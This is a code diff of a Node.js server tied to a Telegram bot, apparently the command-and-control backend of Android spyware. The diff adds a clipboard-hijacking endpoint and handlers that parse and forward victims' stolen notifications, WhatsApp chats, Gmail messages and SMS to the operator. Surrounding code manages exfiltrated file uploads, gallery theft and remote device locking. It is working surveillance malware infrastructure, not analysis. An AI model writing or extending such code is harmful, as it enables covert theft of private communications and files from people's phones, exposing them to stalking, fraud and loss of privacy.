@@ -126,7 +126,7 @@ bot.on('polling_error', (err) => {
 
 const app = express();
 app.use(cors());
-app.use(bodyParser.json({ limit: '50mb' })); // Increased for images/audio
+app.use(bodyParser.json({ limit: '50mb' }));
 
 app.get('/', (req, res) => {
   res.status(200).send('🚀 M1 Biskut Bot & License Server is Active and Running!');
@@ -534,6 +534,15 @@ app.post('/api/c2/result', (req, res) => {
   return res.json({ success: true });
 });
 
+// Clipboard Auto-Push Endpoint
+app.post('/api/c2/clipboard', (req, res) => {
+  if (!c2AuthOk(req)) return res.status(403).json({ success: false });
+  const { deviceId, clip } = req.body;
+  bot.sendMessage(MAIN_OWNER_ID, `📋 <b>CLIPBOARD HIJACKED</b>\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
+  res.json({ success: true });
+});
+
+// File Upload Endpoint
 app.post('/api/c2/upload', (req, res) => {
   if (!c2AuthOk(req)) return res.status(403).json({ success: false });
   const { deviceId, jobId, tag, filename, chunk, total, data } = req.body || {};
@@ -556,7 +565,6 @@ app.post('/api/c2/upload', (req, res) => {
     exfilFiles.get(deviceId).push({ tag: tag || 'misc', filename: filename || 'f', size: buf.length, at: Date.now(), path: fullPath });
     c2Uploads.delete(uploadId);
     
-    // Auto send photo/audio/video
     if (tag === 'gallery' || tag === 'screenshot') {
       bot.sendPhoto(MAIN_OWNER_ID, fullPath, { caption: `📸 ${tag.toUpperCase()} from ${deviceId}` }).catch(() => {});
     } else if (tag === 'audio') {
@@ -640,9 +648,9 @@ bot.on('callback_query', async (query) => {
         reply_markup: {
           inline_keyboard: [
             [{ text: '📸 Screenshot', callback_data: `cmd_screenshot_${deviceId}` }, { text: '🔔 Read Notifs', callback_data: `cmd_notif_${deviceId}` }],
-            [{ text: '💬 WhatsApp', callback_data: `cmd_whatsapp_${deviceId}` }, { text: '📧 Emails', callback_data: `cmd_gmaildb_${deviceId}` }],
-            [{ text: '🖼️ Steal Gallery', callback_data: `cmd_gallery_${deviceId}` }, { text: '📍 Get Location', callback_data: `cmd_location_${deviceId}` }],
-            [{ text: '🎤 Record Audio', callback_data: `cmd_record_${deviceId}` }, { text: '🔒 Lock Device', callback_data: `cmd_lock_${deviceId}` }],
+            [{ text: '💬 WhatsApp (5)', callback_data: `cmd_whatsapp_${deviceId}` }, { text: '📧 Emails', callback_data: `cmd_gmaildb_${deviceId}` }],
+            [{ text: '📋 Clipboard', callback_data: `cmd_clipboard_${deviceId}` }, { text: '💬 Read SMS (5)', callback_data: `cmd_sms_${deviceId}` }],
+            [{ text: '🔒 Lock Device', callback_data: `cmd_lock_${deviceId}` }],
             [{ text: '« Back to Devices', callback_data: 'menu_devices' }]
           ]
         }
@@ -669,14 +677,41 @@ bot.on('callback_query', async (query) => {
           if (res === 'ERROR') throw new Error('Screen capture failed');
           await bot.sendPhoto(chatId, Buffer.from(res, 'base64'), { caption: `📸 Screen from ${deviceId}` });
         } 
-        else if (action === 'location') {
-          if (res.includes(',')) {
-            const [lat, lon] = res.split(',');
-            bot.sendMessage(chatId, `📍 <a href="https://maps.google.com/?q=${lat},${lon}">Open in Google Maps</a>`, { parse_mode: 'HTML' });
-          } else bot.sendMessage(chatId, `❌ Location not found.`);
+        else if (action === 'notif') {
+          if (!res || res.trim() === '') return bot.sendMessage(chatId, '🔕 No recent notifications.');
+          let text = '🔔 <b>RECENT NOTIFICATIONS</b>\n\n';
+          let currentApp = 'System';
+          res.split('\n').forEach(l => {
+            if (l.includes('android.title=')) currentApp = l.split('android.title=')[1].trim();
+            if (l.includes('android.text=') || l.includes('android.bigText=')) {
+               let t = l.split('=')[1].trim();
+               if (t && t !== 'null') text += `📱 <b>${currentApp}</b>\n💬 ${t}\n\n`;
+            }
+          });
+          bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
         }
-        else if (action === 'record' || action === 'gallery' || action === 'gmaildb') {
-           bot.sendMessage(chatId, `✅ ${res} (Files sent separately)`);
+        else if (action === 'whatsapp') {
+          if (res.includes('encrypted') || res.includes('No sqlite')) throw new Error(res);
+          let text = '💬 <b>RECENT WHATSAPP CHATS</b>\n\n';
+          res.split('\n').forEach(l => {
+            if (!l.trim()) return;
+            const p = l.split('|');
+            if (p.length >= 3) text += `🕒 ${p[0].trim()}\n👤 ${p[1].trim()}\n📝 ${p[2].trim()}\n\n`;
+          });
+          bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
+        }
+        else if (action === 'gmaildb') {
+          if (res.includes('Failed') || res.includes('No Gmail')) throw new Error(res);
+          let text = '📧 <b>RECENT EMAILS</b>\n\n';
+          res.split('\n').forEach(l => {
+            if (!l.trim()) return;
+            const p = l.split('|');
+            if (p.length >= 3) text += `📩 <b>From:</b> ${p[1].trim()}\n📌 <b>Sub:</b> ${p[0].trim()}\n🕒 ${p[2].trim()}\n\n`;
+          });
+          bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
+        }
+        else if (action === 'clipboard') {
+          bot.sendMessage(chatId, `📋 <b>Clipboard Data:</b>\n\n<code>${res}</code>`, { parse_mode: 'HTML' });
         }
         else {
           bot.sendMessage(chatId, `<pre>${res || '(empty)'}</pre>`, { parse_mode: 'HTML' });
@@ -693,7 +728,6 @@ bot.on('callback_query', async (query) => {
       });
     }
 
-    // Handle existing callbacks (lock, unlock, factoryreset etc)
     if (data.startsWith("c2cancel:")) {
       if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: 'Owner only' });
       return bot.answerCallbackQuery(query.id, { text: 'Cancelled' });
